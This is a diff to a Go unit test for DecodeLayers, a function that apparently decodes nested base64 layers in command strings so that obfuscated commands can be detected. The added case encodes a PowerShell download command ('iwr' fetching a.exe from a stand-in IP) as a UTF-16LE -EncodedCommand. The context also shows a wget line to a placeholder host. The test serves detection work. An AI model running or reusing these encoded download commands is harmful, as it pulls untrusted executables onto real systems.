@@ -126,6 +126,15 @@ func TestDecodeLayers(t *testing.T) {
 	if got := DecodeLayers(base64.RawURLEncoding.EncodeToString([]byte("wget -qO- https://a.example/?q=1&r=2")), 1); len(got) != 1 {
 		t.Errorf("base64url: %q", got)
 	}
+	// PowerShell's -EncodedCommand: base64 of UTF-16LE
+	ps := "iwr http://198.51.100.7:8090/a.exe -OutFile a.exe"
+	le := make([]byte, 0, 2*len(ps))
+	for _, c := range []byte(ps) {
+		le = append(le, c, 0)
+	}
+	if got := DecodeLayers("powershell -nop -enc "+base64.StdEncoding.EncodeToString(le), 1); !slices.Equal(got, []string{ps}) {
+		t.Errorf("-enc: %q", got)
+	}
 	// binary (a key, a hash) and plain words are no layer; depth bounds the nesting
 	if got := DecodeLayers("k=3q2+7wABAgMEBQYHCAkKCwwNDg8QERITFBUWFxgZGhscHR4f rejectUnauthorized /usr/local/bin/node", 3); len(got) != 0 {
 		t.Errorf("binary: %q", got)
